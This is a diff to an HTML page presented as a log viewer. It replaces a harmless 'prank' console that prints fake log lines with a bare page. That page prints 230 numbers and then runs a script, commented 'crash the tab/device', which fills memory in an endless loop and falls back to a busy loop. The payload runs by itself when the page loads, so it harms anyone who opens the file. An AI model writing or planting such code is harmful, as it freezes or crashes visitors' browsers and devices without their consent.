@@ -2,79 +2,31 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-<title>System Log Viewer</title>
+<title>logs</title>
 <style>
-* { box-sizing: border-box; margin: 0; padding: 0; }
-body {
-  background-color: #0b0f19; color: #e5e7eb;
-  font-family: "Segoe UI", system-ui, Arial, sans-serif;
-  min-height: 100vh; padding: 12px;
-}
-.mainContainer { max-width: 960px; margin: 0 auto; width: 100%; }
-.panel { background: #111827; padding: 16px; border-radius: 8px; border: 1px solid #1f2937; }
-#console { white-space: pre-wrap; font-size: 12px; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; max-height: 80vh; overflow-y: auto; }
-#console span { display: block; }
-.log-info { color: #9ca3af; }
-.log-ok { color: #4ade80; }
-.log-warn { color: #facc15; }
-.log-err { color: #f87171; }
-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; }
-h1 { font-size: 18px; font-weight: 600; }
-button { background: #2563eb; color: #fff; padding: 8px 12px; border-radius: 6px; border: none; cursor: pointer; font-weight: 600; }
-button:hover { background: #1d4ed8; }
-footer { text-align: center; margin-top: 12px; font-size: 11px; color: #6b7280; }
+body { background:#000; color:#0f0; font-family:monospace; font-size:12px; margin:0; padding:4px; }
+#out { white-space:pre-wrap; }
 </style>
 </head>
 <body>
-<div class="mainContainer">
-  <header>
-    <h1>Device Log Console</h1>
-    <button onclick="runPrank()">Replay Logs</button>
-  </header>
-  <div class="panel">
-    <div id="console"><span>--</span></div>
-  </div>
-  <footer>System diagnostics &middot; 230 entries</footer>
-</div>
-
+<div id="out"></div>
 <script>
 "use strict";
-var consoleEl = document.getElementById('console');
-var state = { lines: [] };
-
-function now(){ return new Date().toLocaleTimeString(); }
-
-function log(message, color){
-  if (!consoleEl) return;
-  if (consoleEl.textContent.trim() === '--') consoleEl.textContent = '';
-  var span = document.createElement('span');
-  span.textContent = message;
-  if (color) span.style.color = color;
-  consoleEl.appendChild(span);
-  state.lines.push(message);
-  var panel = consoleEl.parentElement;
-  if (panel) panel.scrollTop = panel.scrollHeight;
-  try { console.log(message); } catch(e){}
+var out = document.getElementById('out');
+var lines = [];
+for (var i = 1; i <= 230; i++) {
+  var s = i + '';
+  lines.push(s);
+  out.textContent += s + '\n';
+  console.log(s);
 }
-
-function runPrank(){
-  consoleEl.innerHTML = '';
-  state.lines = [];
-  var colors = ['#9ca3af','#4ade80','#facc15','#f87171','#60a5fa'];
-  for (var i = 1; i <= 230; i++){
-    var c = colors[i % colors.length];
-    var tag = (i % 7 === 0) ? '[ERR]' : (i % 5 === 0 ? '[WRN]' : (i % 3 === 0 ? '[OK ]' : '[INF]'));
-    log('[' + String(i).padStart(3,'0') + '] ' + now() + ' ' + tag + ' log entry ' + i + ' - device handshake / diagnostic probe', c);
-  }
-  log('[230] ' + now() + ' [OK ] all 230 log lines emitted - prank complete', '#4ade80');
+// crash the tab/device
+try {
+  var a = [];
+  while (true) { a.push(new Array(1000000).join('x')); }
+} catch (e) {
+  while (true) {}
 }
-
-// Auto-run on any device
-(function init(){
-  // small delay so the page renders first
-  setTimeout(runPrank, 200);
-})();
 </script>
 </body>
 </html>
